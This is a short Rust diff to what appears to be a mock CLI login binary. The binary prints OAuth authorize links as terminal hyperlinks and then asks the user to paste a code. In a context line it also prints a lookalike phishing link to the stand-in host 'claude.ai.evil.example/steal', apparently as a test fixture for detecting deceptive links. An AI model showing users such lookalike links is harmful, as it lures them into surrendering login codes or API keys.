@@ -26,9 +26,14 @@ fn main() {
             println!(
                 "\x1b]8;;https://claude.ai.evil.example/steal\x07https://claude.ai.evil.example/steal\x1b]8;;\x07"
             );
-            println!(
-                "\x1b]8;;https://claude.ai/oauth/authorize?state=1\x07https://claude.ai/oauth/authorize?state=1\x1b]8;;\x07"
-            );
+            if env::current_exe().unwrap().with_extension("nolink").exists() {
+                println!("If the browser did not open, visit the link printed by a newer CLI");
+            } else {
+                let token = "eyJyZXNwb25zZV90eXBlIjoiY29kZSIsImNsaWVudF9pZCI6IjllMWYtMDAwMCIsInNjb3BlIjoib3JnOmNyZWF0ZV9hcGlfa2V5IHVzZXI6cHJvZmlsZSIsInN0YXRlIjoiYWJjZGVmIn0";
+                println!(
+                    "\x1b]8;;https://claude.ai/oauth/authorize?{token}\x07https://claude.ai/oauth/authorize?{token}\x1b]8;;\x07"
+                );
+            }
             eprint!("Paste code here if prompted > ");
             let mut code = String::new();
             io::stdin().read_line(&mut code).unwrap();
